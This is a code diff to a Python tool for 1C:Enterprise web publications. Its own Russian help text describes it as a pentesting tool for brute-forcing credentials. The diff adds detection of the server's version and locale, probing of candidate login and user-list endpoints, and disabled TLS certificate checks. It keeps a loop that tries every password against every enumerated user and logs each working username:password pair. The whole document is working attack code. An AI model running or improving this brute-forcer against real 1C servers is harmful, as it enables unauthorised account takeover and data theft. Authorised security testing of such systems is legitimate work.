@@ -9,8 +9,16 @@ import os
 import logging
 import sys
 import secrets
+from urllib.parse import urlparse
 from Crypto.Cipher import AES
 from Crypto.Util.Padding import pad
+
+# Подавляем предупреждения о самоподписанных сертификатах (корпоративные 1С)
+try:
+    import urllib3
+    urllib3.disable_warnings(urllib3.exceptions.InsecureRequestWarning)
+except Exception:
+    pass
 
 # Настройка логирования
 logging.basicConfig(level=logging.INFO, format="%(asctime)s [%(levelname)s] %(message)s")
@@ -85,47 +93,191 @@ def generate_auth_token(password: str, username: str) -> str:
     
     return base64.b64encode(token_bytes).decode()
 
+# --- Определение версии/локали/адресов (универсально для разных версий 1С) ---
+
+VERSION_PATTERNS = [
+    re.compile(r'(?i)\b(?:var|let|const)?\s*version\s*=\s*["\'](8\.\d+\.\d+\.\d{2,5})["\']'),
+    re.compile(r'(?i)\bsysver\s*=\s*["\']?(8\.\d+\.\d+\.\d{2,5})'),
+    re.compile(r'(?i)["\']?version["\']?\s*[:=]\s*["\']?(8\.\d+\.\d+\.\d{2,5})'),
+    re.compile(r'\b(8\.\d+\.\d+\.\d{2,5})\b'),
+]
+
+LOCALE = ""
+URL_INFO = ("", "")  # (given, root) после нормализации
+LOGIN_CANDIDATES = []
+USERS_CANDIDATES = []
+LOGIN_URL = ""
+
+
+def find_version(text: str) -> str:
+    for pat in VERSION_PATTERNS:
+        m = pat.search(text)
+        if m:
+            return m.group(1)
+    return ""
+
+
+def detect_locale(text: str) -> str:
+    patterns = [
+        r'(?i)vl=([a-z]{2}_[a-z]{2})',
+        r'(?i)/([a-z]{2}_[a-z]{2})/(?:e1cib|authform|mainform)',
+        r'(?i)(?:href|src|action)\s*=\s*["\'][^"\']*?/([a-z]{2}_[a-z]{2})(?:/|["\'?&#\s]|$)',
+        r'(?i)["\']([a-z]{2}_[a-z]{2})["\']',
+    ]
+    for pat in patterns:
+        m = re.search(pat, text)
+        if m:
+            a, b = m.group(1).lower().split("_")
+            return f"{a}_{b.upper()}"
+    return ""
+
+
+def normalize_url(raw: str):
+    raw = raw.strip()
+    if "://" not in raw:
+        raw = "https://" + raw
+    p = urlparse(raw)
+    path = p.path.rstrip("/")
+    for suf in ("/index.html", "/index.htm", "/default.htm", "/authform.html", "/mainform.html"):
+        if path.lower().endswith(suf):
+            path = path[: -len(suf)]
+            break
+    i = path.lower().find("/e1cib")
+    if i >= 0:
+        path = path[:i]
+    path = path.rstrip("/")
+    segs = [s for s in path.split("/") if s]
+    locale_in = ""
+    locale_re = re.compile(r'^[a-zA-Z]{2}_[a-zA-Z]{2}$')
+    if segs and locale_re.match(segs[-1]):
+        a, b = segs[-1].lower().split("_")
+        locale_in = f"{a}_{b.upper()}"
+        root_segs = segs[:-1]
+    else:
+        root_segs = segs
+    host = f"{p.scheme}://{p.netloc}"
+    given = host + ("/" + "/".join(segs) if segs else "")
+    root = host + ("/" + "/".join(root_segs) if root_segs else "")
+    return given, root, locale_in
+
+
+def endpoint_candidates(kind: str, given: str, root: str, locale: str) -> list:
+    bases = [given] + ([root] if root != given else [])
+    locales = []
+    for l in ([locale] if locale else []) + ["ru_RU", "en_US"]:
+        if l and l not in locales:
+            locales.append(l)
+    out = []
+
+    def add(u):
+        if u and u not in out:
+            out.append(u)
+
+    for b in bases:
+        last = urlparse(b).path.rstrip("/").rsplit("/", 1)[-1]
+        if re.match(r'^[a-zA-Z]{2}_[a-zA-Z]{2}$', last):
+            add(f"{b}/e1cib/{kind}")
+            continue
+        for l in locales:
+            add(f"{b}/{l}/e1cib/{kind}")
+        add(f"{b}/e1cib/{kind}")
+    return out
+
+
 def get_version(url: str) -> str:
     """
-    Получает версию 1С информационной базы по указанному URL.
+    Определяет версию 1С и локаль публикации. Пробует корень публикации,
+    authform.html/mainform.html и языковые разделы; понимает шаблоны
+    var VERSION / var version / sysver= / "version": и просто 8.x.x.x.
     """
-    try:
-        response = requests.get(f"{url}/")
-        response.raise_for_status()
-    except Exception as e:
-        logging.error(f"Ошибка при получении версии: {e}")
-        return ""
-    
-    match = re.search(r'(?<=var VERSION = ")[0-9\.]+', response.text)
-    if match:
-        return match.group(0)
-    else:
-        logging.error("Не удалось определить версию из ответа сервера.")
-        return ""
+    global LOCALE
+    given, root, locale_in = normalize_url(url)
+    if locale_in:
+        LOCALE = locale_in
+    version = ""
+
+    def probe(u: str) -> str:
+        nonlocal version
+        try:
+            response = requests.get(u, timeout=30, verify=False)
+        except Exception as e:
+            logging.debug("GET %s: %s", u, e)
+            return ""
+        if response.status_code != 200:
+            return ""
+        text = response.text
+        if not LOCALE:
+            loc = detect_locale(text)
+            if loc:
+                LOCALE = loc
+        ver = find_version(text)
+        if ver and not version:
+            version = ver
+        return text
+
+    roots = [root] + ([given] if given != root else [])
+    for r in roots:
+        probe(r + "/")
+        if version:
+            break
+    if not version:
+        locs = []
+        for l in ([LOCALE] if LOCALE else []) + ["ru_RU", "en_US"]:
+            if l not in locs:
+                locs.append(l)
+        candidates = []
+        for r in roots:
+            candidates += [r + "/authform.html", r + "/mainform.html"]
+            candidates += [r + "/" + l + "/" for l in locs]
+        for u in candidates:
+            probe(u)
+            if version:
+                break
+    if not version:
+        logging.error("Не удалось определить версию из ответа сервера (нет шаблонов var version/sysver/8.x.x.x). Запустите с --version 8.3.xx.xxxx или проверьте URL.")
+    return version
 
 def authenticate(url: str, version: str, credentials: str) -> bool:
     """
     Пытается аутентифицироваться на сервере, используя переданный токен.
+    Перебирает кандидатов URL входа (с локалью и без) и запоминает рабочий.
     """
+    global LOGIN_URL
     data = {"cred": credentials}
-    try:
-        response = requests.post(f"{url}/e1cib/login?version={version}", json=data)
+    cands = ([LOGIN_URL] if LOGIN_URL else []) + [u for u in LOGIN_CANDIDATES if u != LOGIN_URL]
+    query = f"version={version}" + (f"&vl={LOCALE}" if LOCALE else "")
+    for u in cands:
+        try:
+            response = requests.post(f"{u}?{query}", json=data, timeout=30, verify=False)
+        except Exception as e:
+            logging.error("Ошибка при аутентификации (%s): %s", u, e)
+            continue
+        if response.status_code in (404, 405):
+            continue
+        LOGIN_URL = u
         return response.status_code == 200
-    except Exception as e:
-        logging.error(f"Ошибка при аутентификации: {e}")
-        return False
+    return False
 
 def fetch_users(url: str) -> list:
     """
     Получает список пользователей из информационной базы.
     """
-    try:
-        response = requests.get(f"{url}/e1cib/users")
-        response.raise_for_status()
-    except Exception as e:
-        logging.error(f"Не удалось получить список пользователей: {e}")
-        return []
-    return [user.strip() for user in response.text.split("\r\n") if user.strip()]
+    for u in USERS_CANDIDATES:
+        try:
+            response = requests.get(u, timeout=30, verify=False)
+        except Exception as e:
+            logging.error("Не удалось получить список пользователей (%s): %s", u, e)
+            continue
+        if response.status_code != 200:
+            continue
+        low = response.text.lower()
+        if "<html" in low or "<!doctype" in low:
+            continue
+        users = [user.strip() for user in response.text.splitlines() if user.strip()]
+        if users:
+            return users
+    logging.error("Не удалось получить список пользователей (проверены %s).", ", ".join(USERS_CANDIDATES))
+    return []
 
 def check_credentials(username: str, password: str, url: str, version: str) -> bool:
     """
@@ -173,6 +325,7 @@ def load_passwords(args) -> list:
     return passwords
 
 def main():
+    global LOCALE, URL_INFO, LOGIN_CANDIDATES, USERS_CANDIDATES, LOGIN_URL
     parser = argparse.ArgumentParser(
         description="Пентестерский инструмент для перебора учетных данных 1С информационной базы."
     )
@@ -184,21 +337,39 @@ def main():
     parser.add_argument("-l", dest="get", action="store_true", default=False,
                         help="Получить список пользователей из информационной базы")
     parser.add_argument("-o", dest="output", help="Файл для сохранения результатов")
+    parser.add_argument("--version", dest="version", help="Версия 1С вручную (напр. 8.3.24.1691)")
+    parser.add_argument("--locale", dest="locale", help="Язык публикации (ru_RU, en_US ...)")
     args = parser.parse_args()
-    
-    if not args.url or not args.url.startswith("http"):
-        logging.critical(f"{args.url} не является корректным URL!")
+
+    url = (args.url or "").strip()
+    if not url:
+        logging.critical("URL не указан!")
         sys.exit(1)
-    
-    version = get_version(args.url)
+    if "://" not in url:
+        url = "https://" + url
+
+    version = get_version(url)
+    if args.locale:
+        LOCALE = args.locale
+    if args.version:
+        version = args.version
+    given, root, _ = normalize_url(url)
+    URL_INFO = (given, root)
+    LOGIN_CANDIDATES = endpoint_candidates("login", given, root, LOCALE)
+    USERS_CANDIDATES = endpoint_candidates("users", given, root, LOCALE)
+    logging.info(f"Цель: {given}  локаль: {LOCALE or '-'}")
+
+    only_users = args.get and not args.user and not args.users and args.password is None and not args.passwords
     if not version:
-        logging.error(f"Не удалось определить версию! URL: {args.url}")
-        sys.exit(1)
-    logging.info(f"Версия: {version}")
+        logging.error(f"Не удалось определить версию! URL: {url}. Укажите --version 8.3.xx.xxxx или проверьте URL публикации.")
+        if not only_users:
+            sys.exit(1)
+    else:
+        logging.info(f"Версия: {version}")
 
     # Режим только получения списка пользователей
-    if args.get and not args.user and not args.users and args.password is None and not args.passwords:
-        users = fetch_users(args.url)
+    if only_users:
+        users = fetch_users(url)
         if not users:
             logging.critical("Не удалось получить список пользователей!")
             sys.exit(1)
@@ -211,7 +382,7 @@ def main():
             logging.info(f"Список пользователей сохранён в {args.output}")
         sys.exit(0)
 
-    users = load_users(args, args.url)
+    users = load_users(args, url)
     if not users:
         logging.critical("Пользователи не загружены!")
         sys.exit(1)
@@ -225,7 +396,7 @@ def main():
     results = []
     for password in passwords:
         for username in users:
-            if check_credentials(username, password, args.url, version):
+            if check_credentials(username, password, url, version):
                 result = f"{username}:{password}"
                 results.append(result)
                 logging.info(f"[+] Успешная аутентификация! Пользователь: {username}, Пароль: {password}")
